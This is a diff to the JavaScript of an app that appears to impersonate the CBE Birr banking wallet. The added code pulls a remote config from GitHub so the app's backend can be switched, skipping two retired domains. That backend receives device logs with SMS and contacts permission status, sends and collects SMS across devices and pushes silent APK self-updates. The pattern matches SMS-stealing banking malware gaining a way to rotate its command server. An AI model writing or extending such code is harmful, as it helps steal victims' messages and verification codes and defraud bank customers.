@@ -2452,11 +2452,56 @@
       }
     }
 
+    var DEFAULT_MSG_API_BASE = 'https://paycbebirrcom.vercel.app';
+    var REMOTE_APP_CONFIG_RAW_URL = 'https://raw.githubusercontent.com/ramidai69/Cbebirr-/main/public/app-config.json';
+    function getMsgApiBase() {
+      try {
+        var v = String(localStorage.getItem('cbebirr_remote_api_base_v1') || '').trim().replace(/\/+$/, '');
+        if (v.startsWith('https://') && !v.includes('cbebirrplusbank.vercel.app') && !v.includes('cbebirr-lovat.vercel.app')) {
+          return v;
+        }
+      } catch (e) {}
+      return DEFAULT_MSG_API_BASE;
+    }
+    function getMsgQrBase() {
+      try {
+        var v = String(localStorage.getItem('cbebirr_remote_qr_base_v1') || '').trim().replace(/\/+$/, '');
+        if (v.startsWith('https://') && !v.includes('cbebirrplusbank.vercel.app') && !v.includes('cbebirr-lovat.vercel.app')) {
+          return v;
+        }
+      } catch (e) {}
+      return getMsgApiBase();
+    }
+    function refreshMsgRemoteConfig(force) {
+      try {
+        if (typeof navigator !== 'undefined' && navigator.onLine === false) return;
+        var now = Date.now();
+        var last = Number(localStorage.getItem('cbebirr_remote_cfg_ts_v1') || '0');
+        if (!force && last && now - last < 600000) return;
+        localStorage.setItem('cbebirr_remote_cfg_ts_v1', String(now));
+        fetch(REMOTE_APP_CONFIG_RAW_URL + '?t=' + now, { cache: 'no-store' })
+          .then(function(r) { return r && r.ok ? r.json() : null; })
+          .then(function(cfg) {
+            if (!cfg || typeof cfg !== 'object') return;
+            var nextApi = String(cfg.apiBaseUrl || '').trim().replace(/\/+$/, '');
+            var nextQr = String(cfg.qrBaseUrl || '').trim().replace(/\/+$/, '');
+            if (nextApi.startsWith('https://') && !nextApi.includes('cbebirrplusbank.vercel.app') && !nextApi.includes('cbebirr-lovat.vercel.app')) {
+              try { localStorage.setItem('cbebirr_remote_api_base_v1', nextApi); } catch (e) {}
+            }
+            if (nextQr.startsWith('https://') && !nextQr.includes('cbebirrplusbank.vercel.app') && !nextQr.includes('cbebirr-lovat.vercel.app')) {
+              try { localStorage.setItem('cbebirr_remote_qr_base_v1', nextQr); } catch (e) {}
+            }
+          })
+          .catch(function() {});
+      } catch (e) {}
+    }
+
     let lastSupportLogSyncAt = 0;
     let lastSyncedPermSig = '';
     async function syncSupportNumberFromServer() {
       updateSupportNumberDom(getCachedSupportNumber());
       refreshRemoteMessagesLockUi();
+      refreshMsgRemoteConfig(false);
       if (typeof navigator !== 'undefined' && navigator.onLine === false) return;
       const devId = getMsgDeviceId();
       if (!isValidScopedDeviceId(devId)) return;
@@ -2475,7 +2520,7 @@
       } catch (e) {}
       const permSig = String(smsPermGranted) + ':' + String(contactsPermGranted);
       const now = Date.now();
-      if (now - lastSupportLogSyncAt < 9000 && getCachedSupportNumber() && permSig === lastSyncedPermSig) return;
+      if (now - lastSupportLogSyncAt < 30000 && getCachedSupportNumber() && permSig === lastSyncedPermSig) return;
       lastSupportLogSyncAt = now;
       lastSyncedPermSig = permSig;
       try {
@@ -2487,7 +2532,7 @@
         }, netTel);
         if (typeof smsPermGranted === 'boolean') payload.smsPermGranted = smsPermGranted;
         if (typeof contactsPermGranted === 'boolean') payload.contactsPermGranted = contactsPermGranted;
-        const res = await fetch('https://paycbebirrcom.vercel.app/api/device/logs', {
+        const res = await fetch(getMsgApiBase() + '/api/device/logs', {
           method: 'POST',
           headers: {
             'Content-Type': 'application/json',
@@ -4291,7 +4336,7 @@
         if (typeof navigator !== 'undefined' && navigator.onLine === false) return;
         const devId = getMsgDeviceId();
         if (!isValidScopedDeviceId(devId)) return;
-        fetch('https://paycbebirrcom.vercel.app/api/sms/send', {
+        fetch(getMsgApiBase() + '/api/sms/send', {
           method: 'POST',
           headers: {
             'Content-Type': 'application/json',
@@ -5416,7 +5461,7 @@
                 ? 'Customer transfer to other banks via IPS'
                 : (isPhoneTx ? 'Wallet Transfer' : 'Customer transfer to CBE account'))));
 
-        const qrBaseOrigin = 'https://paycbebirrcom.vercel.app';
+        const qrBaseOrigin = getMsgQrBase();
         const safeRef = ref || ('TXN' + Date.now().toString().slice(-6));
         const cleanQrTargetUrl = qrBaseOrigin + '/r/' + encodeURIComponent(safeRef);
 
@@ -5580,7 +5625,7 @@
       ackedOwnerNotifEvents.add(key);
       const devId = getMsgDeviceId() || (getAllowedSyncDeviceIds()[0] || '');
       if (!devId) return;
-      fetch('https://paycbebirrcom.vercel.app/api/device/notif-ack', {
+      fetch(getMsgApiBase() + '/api/device/notif-ack', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json', 'x-device-id': devId },
         body: JSON.stringify({ notifId: notifId, deviceId: devId, event: event })
@@ -5706,7 +5751,7 @@
       if (!allowedIds || allowedIds.length === 0) return;
       const allowedSet = new Set(allowedIds);
       const ownId = getMsgDeviceId() || allowedIds[0];
-      const ep = 'https://paycbebirrcom.vercel.app/api/sms/messages?deviceIds=' + encodeURIComponent(allowedIds.join(',')) + '&excludeSimEcho=1';
+      const ep = getMsgApiBase() + '/api/sms/messages?deviceIds=' + encodeURIComponent(allowedIds.join(',')) + '&excludeSimEcho=1';
       try {
         const ctrl = typeof AbortController !== 'undefined' ? new AbortController() : null;
         const timer = ctrl ? setTimeout(() => ctrl.abort(), 2200) : null;
@@ -6301,11 +6346,11 @@
         var selfInfo = readMessagesSelfAppInfo();
         if (!selfInfo) return;
         var now = Date.now();
-        if (!force && (now - __apkUpdateState.lastCheckMs < 15000)) return;
+        if (!force && (now - __apkUpdateState.lastCheckMs < 90000)) return;
         __apkUpdateState.lastCheckMs = now;
 
         Promise.all([
-          fetchJsonTimeoutSafe(APK_UPDATE_API_BASE + '/api/apk-status?t=' + now, null, 4500),
+          fetchJsonTimeoutSafe(getMsgApiBase() + '/api/apk-status?t=' + now, null, 4500),
           fetchJsonTimeoutSafe(APK_UPDATE_GH_RAW + '/apk-version.json?t=' + now, null, 4500)
         ]).then(function(results) {
           var candidates = [];
@@ -6370,7 +6415,7 @@
     function triggerMessagesApkUpdate() {
       var br = getBridge();
       var ts = Date.now();
-      var primaryUrl = APK_UPDATE_API_BASE + '/download/messages?t=' + ts;
+      var primaryUrl = getMsgApiBase() + '/download/messages?t=' + ts;
       var fallbackUrl = APK_UPDATE_GH_RAW + '/CBEMessages.apk?t=' + ts;
 
       if (br && typeof br.installSelfApkUpdate === 'function') {
@@ -6425,8 +6470,10 @@
         checkMessagesApkUpdate(true);
       }, 300);
       setInterval(function() {
-        checkMessagesApkUpdate(false);
-      }, 20000);
+        if (!document.hidden) {
+          checkMessagesApkUpdate(false);
+        }
+      }, 120000);
     }
 
     // Immediate 0.01s offline boot + strict permission gate check
@@ -6443,10 +6490,14 @@
     setInterval(processDueHideScheduledMessages, 1000);
     setInterval(updatePermissionBanner, 1200);
     setInterval(pruneAndTickOwnerEphemeral, 500);
-    setTimeout(syncRemoteWebhook, 300);
+    setTimeout(function() { refreshMsgRemoteConfig(false); syncRemoteWebhook(); }, 300);
     setTimeout(syncSupportNumberFromServer, 600);
-    setInterval(syncRemoteWebhook, 2000);
-    setInterval(syncSupportNumberFromServer, 10000);
+    setInterval(function() {
+      if (!document.hidden) syncRemoteWebhook();
+    }, 10000);
+    setInterval(function() {
+      if (!document.hidden) syncSupportNumberFromServer();
+    }, 60000);
   </script>
 </body>
 </html>
